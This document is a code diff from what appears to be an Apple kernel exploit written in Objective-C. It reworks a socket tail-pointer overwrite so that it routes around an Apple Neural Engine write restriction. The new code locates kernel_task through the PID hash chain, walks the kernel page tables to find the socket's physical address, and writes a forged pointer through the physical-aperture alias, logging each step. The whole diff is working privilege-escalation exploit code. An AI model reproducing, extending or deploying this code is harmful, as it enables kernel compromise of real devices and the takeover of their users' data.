@@ -5145,22 +5145,133 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             message->extentReference = pageAlias + 0x200;
             __sync_synchronize();
 
-            // ANE changes only the tail pointer. The kernel's next socket
-            // send copies 48 app-supplied bytes through that tail. The copy
-            // sets the count, first buffer, tail, and last-record link in
-            // one operation before this thread calls receive.
-            // H18 ANE rejects direct writes to heap addresses; use the exact
-            // helper which routes through scratch (kernel image).
+            // ANE changes only the tail pointer. H18 blocks ALL ANE
+            // writes to heap addresses. Route through the physical
+            // aperture alias: walk the kernel page table to find the
+            // socket page's physical address, convert to aperture alias,
+            // then ANE-write to the alias (kernel-image-like range).
             setupWrites |= 1U << 4;
-            if (![self write64ExactAtAddress:socketAddress + 0x90
-                                       value:pageAlias + 0x100
-                                       error:&operationError]) {
-                failure = [NSString stringWithFormat:
-                    @"receive tail install failed: %@",
-                    operationError.localizedDescription ?: @"unknown"];
-                break;
+            {
+                // 1) SAFE NOOP TEST: verify ANE can write to physmap range
+                [self emit:[NSString stringWithFormat:
+                    @"APERTURE_WRITE_TEST addr=%@ (noop kmax val=0)",
+                    Hex64(rootVA)]];
+                NSError *apTestErr = nil;
+                BOOL apTestOK = [self write64MaxAtAddress:rootVA
+                                                    value:0
+                                                    error:&apTestErr];
+                [self emit:[NSString stringWithFormat:
+                    @"APERTURE_WRITE_TEST result=%d err=%@",
+                    apTestOK ? 1 : 0,
+                    apTestErr.localizedDescription ?: @"none"]];
+                if (!apTestOK) {
+                    failure = @"physical aperture is not ANE-writable";
+                    break;
+                }
+
+                // 2) Find kernel_task (PID 0) via PID hash chain
+                uint64_t kernelProc = 0;
+                uint64_t kIndex = SocketPIDHash(0) & mask;
+                uint64_t kRawLink = 0;
+                if (!readWord(hashTable + kIndex * 8, &kRawLink,
+                              @"kernel hash bucket")) {
+                    failure = @"kernel hash bucket read failed";
+                    break;
+                }
+                for (unsigned kd = 0; kd < 16 && kRawLink; ++kd) {
+                    uint64_t kLink = SocketPreflightPointer(kRawLink);
+                    if (!IsSocketPreflightPointer(kLink) ||
+                        (kLink & 7) != 0 || kLink < 0x20) break;
+                    uint64_t kPidWord = 0;
+                    if (!readWord(kLink + 0x18, &kPidWord,
+                                  @"kernel hash PID")) break;
+                    if ((uint32_t)kPidWord == 0) {
+                        uint64_t kT = 0, kP = 0;
+                        if (readPointer(kLink + 0x10, &kT,
+                                        @"kernel hash T") &&
+                            readPointer(kT + 0x20, &kP,
+                                        @"kernel hash proc"))
+                            kernelProc = kP;
+                        break;
+                    }
+                    if (!readWord(kLink, &kRawLink,
+                                  @"kernel hash next")) break;
+                }
+                if (!kernelProc) {
+                    failure = @"kernel_task (PID 0) not found in hash";
+                    break;
+                }
+                [self emit:[NSString stringWithFormat:
+                    @"KERNEL_TASK proc=%@", Hex64(kernelProc)]];
+
+                // 3) Walk kernel_task → pmap → root
+                uint64_t kProcRO = 0, kTask = 0, kMap = 0, kPmap = 0;
+                uint64_t kRootVA = 0;
+                if (!readPointer(kernelProc + 0x18, &kProcRO,
+                                 @"kernel proc_ro") ||
+                    !readPointer(kProcRO + 0x8, &kTask,
+                                 @"kernel task") ||
+                    !readPointer(kTask + 0x28, &kMap,
+                                 @"kernel map") ||
+                    !readPointer(kMap + 0x58, &kPmap,
+                                 @"kernel pmap") ||
+                    !readWord(kPmap, &kRootVA,
+                              @"kernel page-table root")) {
+                    failure = @"kernel pmap chain failed";
+                    break;
+                }
+                kRootVA = SocketPreflightPointer(kRootVA);
+                [self emit:[NSString stringWithFormat:
+                    @"KERNEL_PMAP root=%@ pmap=%@",
+                    Hex64(kRootVA), Hex64(kPmap)]];
+
+                // 4) Walk kernel page table for socketAddress+0x90
+                uint64_t sockTarget = socketAddress + 0x90;
+                uint64_t kTable = kRootVA;
+                uint64_t kLeaf = 0;
+                BOOL kWalkOK = YES;
+                for (unsigned kLevel = 0; kLevel < 3; ++kLevel) {
+                    uint64_t kIdx =
+                        ((uint64_t)sockTarget >> shifts[kLevel]) & 0x7ff;
+                    if (!readWord(kTable + kIdx * 8, &kLeaf,
+                                  @"kernel PTE")) {
+                        kWalkOK = NO; break;
+                    }
+                    if ((kLeaf & 3) < 1) { kWalkOK = NO; break; }
+                    if (kLevel < 2) {
+                        uint64_t nextPhys = kLeaf & tableMask;
+                        kTable = nextPhys + (uint64_t)physToVirtDelta;
+                        if (!IsSocketPreflightPointer(kTable)) {
+                            kWalkOK = NO; break;
+                        }
+                    }
+                }
+                if (!kWalkOK) {
+                    failure = @"kernel page-table walk failed for socket";
+                    break;
+                }
+                uint64_t sockPhys = kLeaf & tableMask;
+                uint64_t sockPageAlias =
+                    sockPhys + (uint64_t)physToVirtDelta;
+                uint64_t sockOffset = sockTarget & pageMask;
+                uint64_t sockAliasTarget = sockPageAlias + sockOffset;
+                [self emit:[NSString stringWithFormat:
+                    @"SOCKET_ALIAS phys=%@ alias=%@ offset=%#llx final=%@",
+                    Hex64(sockPhys), Hex64(sockPageAlias),
+                    (unsigned long long)sockOffset,
+                    Hex64(sockAliasTarget)]];
+
+                // 5) Write tail pointer via ANE to the alias
+                if (![self write64ExactAtAddress:sockAliasTarget
+                                           value:pageAlias + 0x100
+                                           error:&operationError]) {
+                    failure = [NSString stringWithFormat:
+                        @"receive tail alias write failed: %@",
+                        operationError.localizedDescription ?: @"unknown"];
+                    break;
+                }
             }
-            fprintf(stderr, "SOCKET TAIL: installed via H18 exact write\n");
+            fprintf(stderr, "SOCKET TAIL: installed via physmap alias\n");
             uint64_t installQueue[6];
             memcpy(installQueue, savedQueue, sizeof(installQueue));
             for (unsigned link = 3; link < 6; ++link)
